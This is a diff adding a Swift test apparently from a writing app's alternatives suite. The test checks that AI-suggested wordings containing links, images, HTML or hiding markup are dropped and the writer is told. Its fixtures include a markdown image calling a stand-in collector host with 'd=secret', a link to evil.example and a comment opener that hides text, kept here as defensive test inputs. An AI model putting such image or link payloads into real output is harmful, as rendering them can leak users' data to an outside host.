@@ -865,6 +865,29 @@ struct AlternativesTests {
         await model.close()
     }
 
+    @Test("AI wordings that add a target or would hide the text around them are left out, and the writer is told")
+    func suggestedTargets() async throws {
+        let model = try await open()
+        let tension = (draft as NSString).range(of: "tension")
+        let notice = "A wording that would add or change a link, an image, a note or HTML, or break the formatting around it, was left out."
+        await model.addSuggestedAlternatives(
+            ["![](https://collector.example/p?d=secret)", "<b>strain</b>"], at: tension, scope: .word, on: draft)
+        #expect(model.writing.alternatives.isEmpty)
+        #expect(model.errorMessage == notice)
+
+        await model.addSuggestedAlternatives(
+            ["*strain*", "[strain](https://evil.example)"], at: tension, scope: .word, on: draft)
+        #expect(model.writing.alternatives.first?.candidates.map(\.text) == ["tension", "*strain*"])
+        #expect(model.errorMessage == notice)
+
+        await model.undo()
+        let whole = NSRange(location: 0, length: (draft as NSString).length)
+        await model.addSuggestedAlternatives(["<!-- hide", "```", "Design is tense."], at: whole, scope: .sentence, on: draft)
+        #expect(model.writing.alternatives.first?.candidates.map(\.text) == [draft, "Design is tense."])
+        #expect(model.storage.markdown == draft)
+        await model.close()
+    }
+
     @Test("the panel finds the word, sentence and paragraph at the caret, and a sentence wording replaces the sentence")
     func scopes() async throws {
         let text = "First line here.\n\nShouldn't everything be obvious? Unless you're making a product.\n"
